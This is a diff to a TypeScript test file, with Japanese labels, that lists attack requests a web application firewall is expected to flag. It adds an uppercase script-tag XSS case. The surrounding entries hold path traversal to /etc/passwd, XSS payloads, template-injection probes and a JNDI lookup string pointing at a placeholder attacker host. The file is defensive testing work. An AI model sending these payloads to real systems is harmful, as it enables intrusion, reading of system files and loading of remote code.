@@ -36,6 +36,7 @@ const attacks: Array<[string, WafRequestInput, string]> = [
   ["パス書き換え", req("/api/public/works-money-flow", q({ year: "../../etc/passwd" })), "path_traversal"],
   ["エンコード済みパス書き換え", req("/sample/%2e%2e%2f%2e%2e%2fetc%2fpasswd"), "path_traversal"],
   ["XSS", req("/sample", q({ q: "<script>alert(1)</script>" })), "xss"],
+  ["XSS 大文字スクリプト", req("/sample", q({ q: "<SCRIPT>alert(1)</SCRIPT foo>" })), "xss"],
   ["XSS エンティティ", req("/sample", q({ q: "&#x3C;img src=x onerror=alert(1)&#x3E;" })), "xss"],
   ["JNDI", req("/", "", "${jndi:ldap://evil.invalid/a}"), "template_injection"],
   ["SSTI", req("/sample", q({ name: "{{7*7}}" })), "template_injection"],
